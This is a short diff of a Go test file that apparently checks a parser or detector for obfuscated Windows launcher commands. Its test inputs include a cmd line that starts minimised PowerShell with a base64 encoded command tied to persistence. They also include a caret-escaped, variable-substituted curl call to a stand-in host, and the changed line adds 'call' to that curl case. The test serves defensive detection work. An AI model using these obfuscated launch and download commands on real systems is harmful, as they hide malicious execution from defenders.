@@ -62,7 +62,7 @@ func TestRunLauncherRest(t *testing.T) {
 		{`cmd /c "start /min "" powershell -enc ` + b + ` & powershell -c Get-Date"`,
 			`[launcher (cmd): "-enc ` + b + `\nGet-Date"][encoded-command (utf-16le): "` + persist + `\nGet-Date"]`, url},
 		// cmd takes the caret out and fills the variable in.
-		{`cmd /c "set h=exam@ple&& curl ht^tp://%h:@=%.com/4 & powershell -c Get-Date"`,
+		{`cmd /c "set h=exam@ple&& call curl ht^tp://%h:@=%.com/4 & powershell -c Get-Date"`,
 			`[launcher (cmd): "Get-Date"]`, []string{"http://example.com/4"}},
 	})
 }
